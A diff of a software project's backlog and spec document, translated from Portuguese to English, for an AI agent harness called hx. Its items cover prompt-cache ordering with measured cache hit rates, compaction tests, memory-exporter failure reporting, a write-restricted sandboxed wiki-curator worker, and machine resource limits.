-- **Proposta:** dividir `buildBriefing` (`src/wiki/briefing.ts:86`) em catálogo (estável por run) e pré-carga (volátil); ordenar instruções → skills → portões → catálogo → pré-carga/design → tarefa. Só entra se a medição mostrar ganho.
-- **Arquivos:** `src/orchestrator/machine.ts`, `src/wiki/briefing.ts`; `test/wiki/briefing.test.ts`.
-- **Esforço** P · **Risco** reordenar muda o que o modelo lê primeiro · **P2** · **Condicionado:** Q12.1 mergeado e `cacheHitRate` de ≥ 3 runs reais com wiki ativa · **Revisto (Q62):** segue condicionado, sem dado (0 dos 28 runs com wiki ativa). Teto de ganho pequeno: sem wiki o cache já acerta 0,89–0,94 nos 7 runs com `cachedTokens`; se a medição com wiki não mostrar os +5 pp da Q41.2, fecha · **Implementado (2026-10-07, A83):** `018a960` — `buildBriefing` devolve `catalog` (`<wiki>`) e `preload` (`<wiki_preload>`); a 1ª mensagem fica instruções → CONTEXT.md → `<available_skills>` → `<run_context>` (com `<validation_gates>`) → `<wiki>` → `<wiki_preload>` → design → `<task>`. Q41.1 coberto por `test/wiki/briefing.test.ts` e `test/orchestrator/wiki-integration.test.ts`; Q41.2 (medição k=3) pendente · **Medido (2026-10-07, Q41.2): não atendido.** k=3 por braço, wiki alterada entre runs (`claude-sonnet-5-5`, `--no-review`, projeto `hx init`): `cacheHitRate` médio antes (`010e704`) 66,67% → depois (`6eaab39`) 66,87% (+0,20 p.p.); runs 2–3: 71,62% → 71,84% (+0,22 p.p.); nenhuma run pior. Causa: o hx não emite `cache_control` e a 1ª mensagem é uma string única, então o cache entre runs para no fim do system (1ª chamada: 6440/6700 tokens em cache, constantes com a wiki mudando); a ordem nova só renderia com um breakpoint explícito depois de `</validation_gates>`. Conforme A83, a ordem fica e o item fecha sem ganho comprovado. Runs `20261007T182739-981afd`, `182835-d7716b`, `182846-c6b0b1` (antes); `182902-f7703e`, `182917-040c08`, `182930-8453b9` (depois) · **Breakpoint explícito (2026-10-07, Q41.3):** sonda real no CLIProxy com `claude-sonnet-5-5` (duas chamadas, mesmo bloco grande, fim diferente): 1ª mensagem como string → 2ª chamada com `cached_tokens` 0 (o proxy reescreve 21775 tokens); como partes sem marca → o proxy põe o breakpoint só no fim da 1ª parte (21758 em cache mesmo com duas partes grandes estáveis, 43408 tokens); com `cache_control: {type: "ephemeral"}` na 2ª parte → 43386 em cache. `gpt-oss-120b-medium` aceita o campo sem erro e o ignora; `gpt-5.5` sem cota no dia (429). Implementação: `src/kernel/prompt-cache.ts` acha o fim da parte estável (antes do `<handoff>` do 1º `<run_context>`, que muda por fase, senão depois do `</run_context>`; marcas em começo de linha, as mesmas de `src/prompts/run-context.ts`) e o `LLMClient` parte só no fio a 1ª mensagem de usuário em `[estável + cache_control, resto]`, por modelo tentado e só para modelos Claude; mensagens internas, compactação (Q42), payload dos eventos e contagem de tokens seguem com a string, e o pedido a outros modelos sai byte a byte igual. Medido antes de escolher a fronteira: entre runs do mesmo projeto a 1ª mensagem só diverge dentro do catálogo da wiki. `test/kernel/prompt-cache.test.ts` "Q41.3". **Q41.2 medido de novo: atendido.** Mesma receita (k=3, wiki alterada entre runs): antes (`main` `8a24741`) `cacheHitRate` 56,84% / 72,09% / 72,01% (média 66,98%), 1ª chamada do `main` com 0 / 6829 / 6829 tokens em cache; depois (`6e2c9d1`) 91,04% / 87,02% / 86,89% (média 88,32%, +21,34 p.p.; runs 2–3: 72,05% → 86,95%, +14,90 p.p.), 1ª chamada com 6829 / 10166 / 10166 de ~10,6k; custo equivalente das 3 runs US$ 0,136 → 0,085. A run 1 do braço "antes" partiu com o cache do system frio (0); as runs 2–3 são a comparação limpa. Runs `20261007T213735-426938`, `213747-fcfd7f`, `213758-ab6a48` (antes); `213825-171bd0`, `213836-cb5ffc`, `213855-4b08a3` (depois)
+#### Q41 · Stable → volatile order of the context (conditioned on Q12)
+- **Origin:** wiki session; depends on Q12. **Problem:** `contextBlock()` pushes the `<wiki>` block (which varies with the task and with the catalog) before `<skills_disponiveis>` and `<portoes_de_validacao>` (`src/orchestrator/machine.ts:377,386-390`); everything becomes the prefix of messages[1] (`src/kernel/loop.ts:178`). A new wiki page invalidates the cache of the stable part that comes after it. The proxy passes on `cached_tokens` (A13), so the effect is measurable.
+- **Proposal:** split `buildBriefing` (`src/wiki/briefing.ts:86`) into catalog (stable per run) and preload (volatile); order instructions → skills → gates → catalog → preload/design → task. It only goes in if the measurement shows a gain.
+- **Files:** `src/orchestrator/machine.ts`, `src/wiki/briefing.ts`; `test/wiki/briefing.test.ts`.
+- **Effort** P · **Risk** reordering changes what the model reads first · **P2** · **Conditioned:** Q12.1 merged and `cacheHitRate` from ≥ 3 real runs with an active wiki · **Revisited (Q62):** remains conditioned, without data (0 of the 28 runs with an active wiki). Small gain ceiling: without a wiki the cache already hits 0.89–0.94 in the 7 runs with `cachedTokens`; if the measurement with a wiki does not show Q41.2's +5 pp, it closes · **Implemented (2026-10-07, A83):** `018a960` — `buildBriefing` returns `catalog` (`<wiki>`) and `preload` (`<wiki_preload>`); the 1st message becomes instructions → CONTEXT.md → `<available_skills>` → `<run_context>` (with `<validation_gates>`) → `<wiki>` → `<wiki_preload>` → design → `<task>`. Q41.1 covered by `test/wiki/briefing.test.ts` and `test/orchestrator/wiki-integration.test.ts`; Q41.2 (k=3 measurement) pending · **Measured (2026-10-07, Q41.2): not met.** k=3 per arm, wiki changed between runs (`claude-sonnet-5-5`, `--no-review`, `hx init` project): average `cacheHitRate` before (`010e704`) 66.67% → after (`6eaab39`) 66.87% (+0.20 p.p.); runs 2–3: 71.62% → 71.84% (+0.22 p.p.); no run worse. Cause: hx does not emit `cache_control` and the 1st message is a single string, so the cache between runs stops at the end of the system prompt (1st call: 6440/6700 tokens cached, constant with the wiki changing); the new order would only pay off with an explicit breakpoint after `</validation_gates>`. Per A83, the order stays and the item closes without a proven gain. Runs `20261007T182739-981afd`, `182835-d7716b`, `182846-c6b0b1` (before); `182902-f7703e`, `182917-040c08`, `182930-8453b9` (after) · **Explicit breakpoint (2026-10-07, Q41.3):** real probe on CLIProxy with `claude-sonnet-5-5` (two calls, same large block, different ending): 1st message as a string → 2nd call with `cached_tokens` 0 (the proxy rewrites 21775 tokens); as parts without a mark → the proxy puts the breakpoint only at the end of the 1st part (21758 cached even with two large stable parts, 43408 tokens); with `cache_control: {type: "ephemeral"}` on the 2nd part → 43386 cached. `gpt-oss-120b-medium` accepts the field without error and ignores it; `gpt-5.5` out of quota that day (429). Implementation: `src/kernel/prompt-cache.ts` finds the end of the stable part (before the `<handoff>` of the 1st `<run_context>`, which changes per phase, otherwise after `</run_context>`; marks at the start of a line, the same as in `src/prompts/run-context.ts`) and the `LLMClient` splits, only on the wire, the 1st user message into `[estável + cache_control, resto]`, per model tried and only for Claude models; internal messages, compaction (Q42), event payloads and token counting keep the string, and the request to other models goes out byte for byte the same. Measured before choosing the boundary: between runs of the same project the 1st message only diverges inside the wiki catalog. `test/kernel/prompt-cache.test.ts` "Q41.3". **Q41.2 measured again: met.** Same recipe (k=3, wiki changed between runs): before (`main` `8a24741`) `cacheHitRate` 56.84% / 72.09% / 72.01% (average 66.98%), `main`'s 1st call with 0 / 6829 / 6829 tokens cached; after (`6e2c9d1`) 91.04% / 87.02% / 86.89% (average 88.32%, +21.34 p.p.; runs 2–3: 72.05% → 86.95%, +14.90 p.p.), 1st call with 6829 / 10166 / 10166 of ~10.6k; equivalent cost of the 3 runs US$ 0.136 → 0.085. Run 1 of the "before" arm started with the system cache cold (0); runs 2–3 are the clean comparison. Runs `20261007T213735-426938`, `213747-fcfd7f`, `213758-ab6a48` (before); `213825-171bd0`, `213836-cb5ffc`, `213855-4b08a3` (after)
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q41.1 | Com a wiki alterada entre duas runs, o prefixo até `</portoes_de_validacao>` é idêntico byte a byte | `test/wiki/briefing.test.ts` "Q41.1" |
-| Q41.2 | `cacheHitRate` médio (k=3) não piora e sobe ≥ 5 p.p. com a nova ordem | `hx stats` (Q14) antes/depois |
-| Q41.3 | Para modelos Claude, a 1ª mensagem de usuário vai em partes com `cache_control` no fim da parte estável; para os outros, o pedido não muda; compactação e payload intactos | `test/kernel/prompt-cache.test.ts` "Q41.3" |
+| Q41.1 | With the wiki changed between two runs, the prefix up to `</portoes_de_validacao>` is byte-for-byte identical | `test/wiki/briefing.test.ts` "Q41.1" |
+| Q41.2 | Average `cacheHitRate` (k=3) does not get worse and rises ≥ 5 p.p. with the new order | `hx stats` (Q14) before/after |
+| Q41.3 | For Claude models, the 1st user message goes in parts with `cache_control` at the end of the stable part; for the others, the request does not change; compaction and payload intact | `test/kernel/prompt-cache.test.ts` "Q41.3" |
 
-#### Q42 · Invariante compactação × wiki
-- **Origem:** sessão da wiki. **Problema:** o briefing `<wiki>` vive em messages[1] (`loop.ts:178`); `compact()` preserva a cabeça (`src/kernel/compaction.ts:138`) e `microcompact()` pula `i < 2` (`compaction.ts:103`) — o invariante vale hoje, mas não tinha teste e Q35 vai mexer nesse arquivo.
-- **Proposta:** só teste de guarda (nenhuma mudança em `src/kernel/`).
-- **Arquivos:** `test/kernel/compaction-wiki.test.ts` (novo).
-- **Esforço** P · **Risco** nenhum · **P1** · **Implementado**
+#### Q42 · Compaction × wiki invariant
+- **Origin:** wiki session. **Problem:** the `<wiki>` briefing lives in messages[1] (`loop.ts:178`); `compact()` preserves the head (`src/kernel/compaction.ts:138`) and `microcompact()` skips `i < 2` (`compaction.ts:103`) — the invariant holds today, but it had no test and Q35 is going to touch that file.
+- **Proposal:** guard test only (no change in `src/kernel/`).
+- **Files:** `test/kernel/compaction-wiki.test.ts` (new).
+- **Effort** P · **Risk** none · **P1** · **Implemented**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q42.1 | `compact()` devolve messages[1] com o `<wiki>` idêntico | `test/kernel/compaction-wiki.test.ts` "Q42.1" |
-| Q42.2 | `microcompact()` elide tool results mas não messages[1] | mesmo arquivo "Q42.2" |
-| Q42.3 | Compactação seguida de microcompactação ainda preserva o `<wiki>` | mesmo arquivo "Q42.3" |
+| Q42.1 | `compact()` returns messages[1] with an identical `<wiki>` | `test/kernel/compaction-wiki.test.ts` "Q42.1" |
+| Q42.2 | `microcompact()` elides tool results but not messages[1] | same file "Q42.2" |
+| Q42.3 | Compaction followed by microcompaction still preserves `<wiki>` | same file "Q42.3" |
 
-#### Q43 · ai-memory sob jail falha em silêncio
-- **Origem:** sessão da wiki. **Problema:** A14 — `.catch(() => undefined)` em `src/memory/exporter.ts:42` (`main` @ `885d11a`); sob `ai-jail -- hx mcp` (jail inteiro; o `--no-network` dos workers não afeta o exportador, A17) sem loopback, sem o token ou com a URL padrão errada, nenhuma observação chega e nada avisa. Escopo de projeto instável (A15).
-- **Proposta:** `MemoryExporter.onFailure(sink)`; na 1ª falha de uma run emite `memory_export_failed` (`project`, `firstKind`, `error`) no `EventLog` da run (`src/orchestrator/machine.ts`, fiação de 2 linhas); `hx doctor` (texto e `--json`, chave `memoria`) mostra URL, projeto, alcançabilidade e presença de `$tokenEnv`, e lembra que sob jail é preciso liberar loopback e repassar a variável. A exportação continua sem derrubar a run.
-- **Arquivos:** `src/memory/exporter.ts`, `src/orchestrator/machine.ts`, `src/cli.ts`; testes `test/memory/exporter.test.ts`, `test/cli.test.ts`.
-- **Esforço** P · **Risco** baixo · **P1** · **Implementado** (Q43.1–Q43.5; Q43.5 e o cliente pelo contrato real do ai-memory em `7fb49bf`, exportador pelo `/hook` em `43ac01d`)
+#### Q43 · ai-memory under the jail fails silently
+- **Origin:** wiki session. **Problem:** A14 — `.catch(() => undefined)` in `src/memory/exporter.ts:42` (`main` @ `885d11a`); under `ai-jail -- hx mcp` (whole jail; the workers' `--no-network` does not affect the exporter, A17) without loopback, without the token or with the wrong default URL, no observation arrives and nothing warns. Unstable project scope (A15).
+- **Proposal:** `MemoryExporter.onFailure(sink)`; on a run's 1st failure it emits `memory_export_failed` (`project`, `firstKind`, `error`) in the run's `EventLog` (`src/orchestrator/machine.ts`, 2 lines of wiring); `hx doctor` (text and `--json`, key `memoria`) shows URL, project, reachability and presence of `$tokenEnv`, and reminds that under the jail loopback must be allowed and the variable passed on. Exporting still does not bring down the run.
+- **Files:** `src/memory/exporter.ts`, `src/orchestrator/machine.ts`, `src/cli.ts`; tests `test/memory/exporter.test.ts`, `test/cli.test.ts`.
+- **Effort** P · **Risk** low · **P1** · **Implemented** (Q43.1–Q43.5; Q43.5 and the client following ai-memory's real contract in `7fb49bf`, exporter through `/hook` in `43ac01d`)
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q43.1 | Falha do `observe` emite `memory_export_failed` uma única vez por run, com o erro | `test/memory/exporter.test.ts` "Q43.1" |
-| Q43.2 | O evento de falha não é reexportado (sem laço) | mesmo arquivo "Q43.2" |
-| Q43.3 | `hx doctor` mostra ai-memory inalcançável e token ausente (texto e JSON) | `test/cli.test.ts` "Q43.3" |
-| Q43.4 | O orquestrador liga o sink ao `EventLog` da run | inspeção de `Orchestrator.create` em `src/orchestrator/machine.ts` |
-| Q43.5 | Com `[memory].enabled = true` e sem `[memory].project`, o doctor avisa que o projeto vem do nome da pasta (instável em worktree, A15) | `test/cli.test.ts` e `test/config.test.ts` "Q43.5" |
+| Q43.1 | An `observe` failure emits `memory_export_failed` only once per run, with the error | `test/memory/exporter.test.ts` "Q43.1" |
+| Q43.2 | The failure event is not re-exported (no loop) | same file "Q43.2" |
+| Q43.3 | `hx doctor` shows an unreachable ai-memory and a missing token (text and JSON) | `test/cli.test.ts` "Q43.3" |
+| Q43.4 | The orchestrator wires the sink to the run's `EventLog` | inspection of `Orchestrator.create` in `src/orchestrator/machine.ts` |
+| Q43.5 | With `[memory].enabled = true` and without `[memory].project`, the doctor warns that the project comes from the folder name (unstable in a worktree, A15) | `test/cli.test.ts` and `test/config.test.ts` "Q43.5" |
 
-#### Q44 · Worker `wiki-curator` sob jail
-- **Origem:** sessão da wiki. **Problema:** o curador do workflow `spec` roda com as permissões do perfil `curator`, e o escopo é conferido só depois, pelo portão `escopo-docs` (`src/workflows/spec.ts`, `scopeGate`). Um worker com `write_paths = ["docs/**"]` (ADR-0016) impediria a escrita fora em vez de reprová-la. Mas A12 mostra que, em `--lockdown`, o git de um worktree não responde — com Q40 isso reprova o escopo sempre.
-- **Proposta:** perfil de worker `wiki-curator` em `.hx/workers.toml` com `write_paths = ["docs/**"]`; o portão `escopo-docs` continua como defesa em profundidade, rodando fora do jail.
-- **Entregue:** DRAFT e CORRECT do workflow `spec` rodam como `ctx.worker("wiki-curator")` (perfil vanilla `curator`, sem rede, sem `run_command`, skill `wiki`); sem o worker na política, recuam ao agente `curator` com `wiki_curator_fallback`. Como o `hx` não existe dentro do jail, o harness reserva o número e entrega o esqueleto do template; índice, log e lint seguem do harness. A ferramenta host-side `wiki_ingest` grava só em `docs/raw/`. O bloqueio de A12 caiu com Q31 (A12b) e o de escrita em lockdown com o jail por caminho (A18). Jail indisponível falha antes do modelo (`WorkerSetupError`, classe `env`/`config`); `jail = false` só é aceito em worker sem `run_command`.
-- **Arquivos:** `.hx/workers.toml`, `src/workflows/spec.ts`, `src/workers/runner.ts`, `src/workers/scoped-fs.ts`, `src/operations/jail.ts`, `src/operations/secrets.ts`.
-- **Esforço** M · **Risco** git em lockdown (A12, resolvido por A12b/A18) · **P2** · **Implementado** (`c0e6335`, `79cd937`, `1ee4127`)
+#### Q44 · `wiki-curator` worker under the jail
+- **Origin:** wiki session. **Problem:** the `spec` workflow's curator runs with the `curator` profile's permissions, and the scope is only checked afterwards, by the `escopo-docs` gate (`src/workflows/spec.ts`, `scopeGate`). A worker with `write_paths = ["docs/**"]` (ADR-0016) would prevent writing outside instead of failing it. But A12 shows that, in `--lockdown`, a worktree's git does not respond — with Q40 that always fails the scope.
+- **Proposal:** worker profile `wiki-curator` in `.hx/workers.toml` with `write_paths = ["docs/**"]`; the `escopo-docs` gate stays as defense in depth, running outside the jail.
+- **Delivered:** the `spec` workflow's DRAFT and CORRECT run as `ctx.worker("wiki-curator")` (vanilla `curator` profile, no network, no `run_command`, skill `wiki`); without the worker in the policy, they fall back to the `curator` agent with `wiki_curator_fallback`. Since `hx` does not exist inside the jail, the harness reserves the number and delivers the template skeleton; index, log and lint stay with the harness. The host-side tool `wiki_ingest` writes only in `docs/raw/`. A12's blocker fell with Q31 (A12b) and the lockdown write blocker with the per-path jail (A18). An unavailable jail fails before the model (`WorkerSetupError`, class `env`/`config`); `jail = false` is only accepted for a worker without `run_command`.
+- **Files:** `.hx/workers.toml`, `src/workflows/spec.ts`, `src/workers/runner.ts`, `src/workers/scoped-fs.ts`, `src/operations/jail.ts`, `src/operations/secrets.ts`.
+- **Effort** M · **Risk** git in lockdown (A12, resolved by A12b/A18) · **P2** · **Implemented** (`c0e6335`, `79cd937`, `1ee4127`)
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q44.1 | Escrita do curador fora de `docs/` é negada na origem (não só reprovada no portão) | `test/workflows/spec-worker.test.ts` e `test/workers/wiki-curator.test.ts` "Q44.1" |
-| Q44.2 | `escopo-docs` continua verde num worktree real | run real do workflow `spec` num worktree — **não exercitado**; entra na validação real (§8.1) |
-| Q44.7, Q44.13 | ai-jail real, ponta a ponta: grava em `docs/`, é negado em `src/`, raiz, `.env` e symlink para fora; escrita que não persiste vira erro, não "ok" | `test/workers/wiki-curator.test.ts` "Q44.7", "Q44.13" (pulados sem `ai-jail`) |
-| Q44.8–Q44.11 | DRAFT e CORRECT rodam como worker; política ampliada por engano ainda reprova no `escopo-docs`; sem worker, recua ao `curator` e avisa | `test/workflows/spec-worker.test.ts` "Q44.8"–"Q44.11" |
-| Q44.12, Q44.15 | Sem ai-jail o worker falha antes do modelo, com `failureClass` `env`/`config`; `jail = false` recusado com `run_command` | `test/workflows/spec-worker.test.ts` "Q44.12"; `test/workers/scoped.test.ts` e `test/workflows/worker-failure.test.ts` "Q44.15" |
-| Q44.14, Q44.18 | Leitura, listagem e busca rodam no processo do hx (zero chamadas ao jail), respeitando escopo, segredos e symlinks; escrita e shell vão ao jail | `test/workers/scoped.test.ts` "Q44.14", "Q44.18" |
-| Q44.17 | `wiki_ingest` só para perfis que a declaram, só de `read_paths` para `write_paths` | `test/workers/scoped.test.ts` "Q44.17" |
+| Q44.1 | The curator's writes outside `docs/` are denied at the source (not just failed at the gate) | `test/workflows/spec-worker.test.ts` and `test/workers/wiki-curator.test.ts` "Q44.1" |
+| Q44.2 | `escopo-docs` stays green in a real worktree | real run of the `spec` workflow in a worktree — **not exercised**; goes into the real validation (§8.1) |
+| Q44.7, Q44.13 | Real ai-jail, end to end: writes in `docs/`, is denied in `src/`, the root, `.env` and a symlink to the outside; a write that does not persist becomes an error, not "ok" | `test/workers/wiki-curator.test.ts` "Q44.7", "Q44.13" (skipped without `ai-jail`) |
+| Q44.8–Q44.11 | DRAFT and CORRECT run as a worker; a policy widened by mistake still fails at `escopo-docs`; without a worker, it falls back to `curator` and warns | `test/workflows/spec-worker.test.ts` "Q44.8"–"Q44.11" |
+| Q44.12, Q44.15 | Without ai-jail the worker fails before the model, with `failureClass` `env`/`config`; `jail = false` refused with `run_command` | `test/workflows/spec-worker.test.ts` "Q44.12"; `test/workers/scoped.test.ts` and `test/workflows/worker-failure.test.ts` "Q44.15" |
+| Q44.14, Q44.18 | Reading, listing and searching run in the hx process (zero calls to the jail), respecting scope, secrets and symlinks; writing and shell go to the jail | `test/workers/scoped.test.ts` "Q44.14", "Q44.18" |
+| Q44.17 | `wiki_ingest` only for profiles that declare it, only from `read_paths` to `write_paths` | `test/workers/scoped.test.ts` "Q44.17" |
 
-#### Q45 · Fronteira de handoff (acréscimo a Q24)
-- **Origem:** sessão da wiki. **Problema:** Q24 retoma pelo `state.json` local; o handoff do ai-memory é outra coisa (ferramenta do agente, A16). Sem fronteira, `hx resume` poderia depender de um servidor opcional.
-- **Proposta:** critérios novos em Q24 (abaixo). Nenhum código novo além de Q24.
-- **Arquivos:** os de Q24. **Esforço** P · **Risco** nenhum · **P2** · **Entregue com ressalva:** o código de resume não toca o ai-memory (confirmado pela auditoria por busca), mas os testes ficaram em `test/workflows/memory-handoff.test.ts` e provam pouco (§12, BAIXA); R3 não os reforçou
+#### Q45 · Handoff boundary (addition to Q24)
+- **Origin:** wiki session. **Problem:** Q24 resumes from the local `state.json`; the ai-memory handoff is something else (an agent tool, A16). Without a boundary, `hx resume` could depend on an optional server.
+- **Proposal:** new criteria in Q24 (below). No new code beyond Q24.
+- **Files:** those of Q24. **Effort** P · **Risk** none · **P2** · **Delivered with a caveat:** the resume code does not touch ai-memory (confirmed by the search audit), but the tests ended up in `test/workflows/memory-handoff.test.ts` and prove little (§12, LOW); R3 did not strengthen them
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q24.4 | `hx resume` funciona com `[memory].enabled = false` (só `state.json`) | `test/workflows/memory-handoff.test.ts` "Q24.4" (fraco: não liga `enabled = false`) |
-| Q24.5 | O resume não reivindica handoff do ai-memory; isso fica com o agente (F27) | `test/workflows/memory-handoff.test.ts` "Q24.5" (fraco: não injeta `MemoryClient` no resume) |
+| Q24.4 | `hx resume` works with `[memory].enabled = false` (only `state.json`) | `test/workflows/memory-handoff.test.ts` "Q24.4" (weak: does not set `enabled = false`) |
+| Q24.5 | Resume does not claim an ai-memory handoff; that stays with the agent (F27) | `test/workflows/memory-handoff.test.ts` "Q24.5" (weak: does not inject a `MemoryClient` into the resume) |
 
-#### Q46 · Promoção ai-memory → wiki (condicionado a dado de uso)
-- **Origem:** sessão da wiki; ADR-0021 item 4. **Problema:** conhecimento descoberto e só registrado no ai-memory não chega à wiki, que é o que o revisor e o CI leem.
-- **Proposta:** `hx wiki ingest` aceita uma página/observação exportada do ai-memory como fonte bruta (com sha256), e o curador a destila numa página da wiki. Nunca automático.
-- **Arquivos:** `src/wiki/` (ingest), `src/cli.ts`.
-- **Esforço** M · **Risco** importar texto não confiável → passa por ingest + revisão · **P3** · **Condicionado:** ≥ 5 casos reais em que a informação existia só no ai-memory · **Fechado com dado (Q62):** 0 chamadas `memory_*` e nenhum `memory-sessions.jsonl` nos 28 runs; reabre com o primeiro caso real · **Implementado (2026-10-07, A84; substitui a nota da Q62):** `9137c41` — `hx wiki ingest <arquivo> --from-ai-memory (--workspace W --project P | --url ai-memory://…)` grava `docs/raw/ai-memory-<página>.md` com sha256, `trust: untrusted` e conteúdo literal cercado, segredos redigidos; reingestão idêntica é idempotente; o lint deixa de aceitar `wiki-lint-ignore` para `raw-alterado` e `frontmatter-incompleto`
+#### Q46 · ai-memory → wiki promotion (conditioned on usage data)
+- **Origin:** wiki session; ADR-0021 item 4. **Problem:** knowledge discovered and only recorded in ai-memory does not reach the wiki, which is what the reviewer and the CI read.
+- **Proposal:** `hx wiki ingest` accepts a page/observation exported from ai-memory as a raw source (with sha256), and the curator distills it into a wiki page. Never automatic.
+- **Files:** `src/wiki/` (ingest), `src/cli.ts`.
+- **Effort** M · **Risk** importing untrusted text → goes through ingest + review · **P3** · **Conditioned:** ≥ 5 real cases where the information existed only in ai-memory · **Closed with data (Q62):** 0 `memory_*` calls and no `memory-sessions.jsonl` in the 28 runs; reopens with the first real case · **Implemented (2026-10-07, A84; supersedes the Q62 note):** `9137c41` — `hx wiki ingest <arquivo> --from-ai-memory (--workspace W --project P | --url ai-memory://…)` writes `docs/raw/ai-memory-<página>.md` with sha256, `trust: untrusted` and fenced literal content, secrets redacted; an identical re-ingestion is idempotent; the lint stops accepting `wiki-lint-ignore` for `raw-alterado` and `frontmatter-incompleto`
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q46.1 | `hx wiki ingest <arquivo exportado do ai-memory>` grava a fonte imutável com sha256 | `test/wiki/command.test.ts` "Q46.1" |
+| Q46.1 | `hx wiki ingest <arquivo exportado do ai-memory>` writes the immutable source with sha256 | `test/wiki/command.test.ts` "Q46.1" |
 
-#### Q47 · Fronteira entre as camadas de memória (docs)
-- **Origem:** sessão da wiki. **Problema:** nenhum documento dizia onde mora "lembre disto" nem a ordem de confiança entre wiki, ai-memory, auto-memory do Claude Code e scratchpad; `AGENTS.md` (até 2026-10-06 em .ai/) (que entra em toda run) não tinha regra.
-- **Proposta:** ADR-0021 + seção curta em `AGENTS.md` (até 2026-10-06 em .ai/).
-- **Arquivos:** `docs/adr/ADR-0021-fronteira-entre-as-camadas-de-memoria-do-agente.md`, `AGENTS.md` (até 2026-10-06 em .ai/).
-- **Esforço** P · **Risco** nenhum · **P1** · **Implementado**
+#### Q47 · Boundary between the memory layers (docs)
+- **Origin:** wiki session. **Problem:** no document said where "remember this" lives nor the order of trust between wiki, ai-memory, Claude Code's auto-memory and the scratchpad; `AGENTS.md` (until 2026-10-06 in .ai/) (which goes into every run) had no rule.
+- **Proposal:** ADR-0021 + a short section in `AGENTS.md` (until 2026-10-06 in .ai/).
+- **Files:** `docs/adr/ADR-0021-fronteira-entre-as-camadas-de-memoria-do-agente.md`, `AGENTS.md` (until 2026-10-06 in .ai/).
+- **Effort** P · **Risk** none · **P1** · **Implemented**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q47.1 | ADR-0021 criado por `hx wiki new adr` e listado no índice | `bun src/cli.ts wiki lint` sem erro; `docs/index.md` |
-| Q47.2 | `AGENTS.md` (até 2026-10-06 em .ai/) tem a regra de memória e continua < 100 linhas | `wc -l .ai/AGENTS.md` |
+| Q47.1 | ADR-0021 created by `hx wiki new adr` and listed in the index | `bun src/cli.ts wiki lint` without error; `docs/index.md` |
+| Q47.2 | `AGENTS.md` (until 2026-10-06 in .ai/) has the memory rule and stays < 100 lines | `wc -l .ai/AGENTS.md` |
 
-### Onda 7 — governança de recursos da máquina
+### Wave 7 — governance of machine resources
 
-#### Q48 · Teto de memória e CPU, admissão e um run pesado por vez
-- **Origem:** pedido do operador (2026-10-04): um run quase esgotou a RAM e a CPU da máquina. A causa não foi documentada; o item não depende dela (teto + admissão + observabilidade). Proposta de uma sessão par validada em A19–A24.
-- **Problema:** nada no hx limitava memória nem CPU. O `Budget` cobre tokens, USD e tempo (`src/kernel/budget.ts:14-27`); o ai-jail 1.21 só limita NPROC/NOFILE/CORE (A19); dois runs simultâneos somavam o consumo, sem aviso.
-- **Proposta (entregue):** módulo `src/kernel/resources.ts`, sem LLM e sem dependência nova. (1) **Admissão:** `MemAvailable` (`/proc/meminfo`) abaixo de `[resources].min_available_mb`, ou load de 1 min acima de `max_load`, recusa o run antes do preflight e de qualquer LLM: `resources_refused`, `halted_resources`, `failureClass` `env`, saída 75. Sem `/proc/meminfo` (macOS) a admissão por memória não se aplica. (2) **Um run pesado por máquina** (`run`, `resume`, `check`, `eval`): trava em `$XDG_RUNTIME_DIR/hx-run.lock` (sem ele, em `tmpdir`); o 2º sai com 75 e a mensagem diz quem segura a trava. `HX_ALLOW_PARALLEL=1` ou `[resources].allow_parallel = true` liberam; filhos do run não disputam (A22). (3) **Teto por cgroup:** o processo do hx entra num scope `systemd --user` com `MemoryMax`, `MemorySwapMax=0`, `CPUQuota`, `TasksMax` e `OOMPolicy=continue` (A20, A21), e `oom_score_adj = 500`. Sem cgroup: `resources_unbounded` no run e aviso no stderr do `check`/`eval`, nunca em silêncio. (4) **OOM:** um filho morto pelo OOM do cgroup (`memory.events` `oom_kill`) fecha o run em `halted_resources` (`env`, retomável), com `resources_oom`. (5) **`[resources]`:** `max_memory_mb` (padrão: 40% da RAM), `cpu_quota_pct` (50 × CPUs, em % do systemd), `max_tasks` (4096), `min_available_mb` (10% da RAM), `max_load` (0, desligado: A24), `allow_parallel` (false); 0 desliga o limite. O teto efetivo aparece no `hx doctor` (texto e `--json`, chave `recursos`) e no `report.json` (`resources`). `doctor`, `wiki` e `version` não passam pela governança.
-- **Arquivos:** `src/kernel/resources.ts` (novo), `src/config/index.ts`, `src/workflows/runner.ts`, `src/workflows/types.ts`, `src/orchestrator/machine.ts`, `src/cli.ts`, `test/preload.ts`; testes `test/kernel/resources.test.ts`, `test/kernel/fixtures/resources-scope.ts`, `test/workflows/resources.test.ts`, `test/cli/resources.test.ts`.
-- **Esforço** M · **Risco** falso positivo da admissão bloqueia runs (0 desliga cada limite; `min_available_mb` é 10% da RAM); hx morto pelo OOM não grava report (o OOM do cgroup escolhe o maior processo, em geral a ferramenta) · **P1** · **Implementado**
+#### Q48 · Memory and CPU ceiling, admission and one heavy run at a time
+- **Origin:** operator's request (2026-10-04): a run nearly exhausted the machine's RAM and CPU. The cause was not documented; the item does not depend on it (ceiling + admission + observability). Proposal from a peer session validated in A19–A24.
+- **Problem:** nothing in hx limited memory or CPU. The `Budget` covers tokens, USD and time (`src/kernel/budget.ts:14-27`); ai-jail 1.21 only limits NPROC/NOFILE/CORE (A19); two simultaneous runs added up their consumption, without warning.
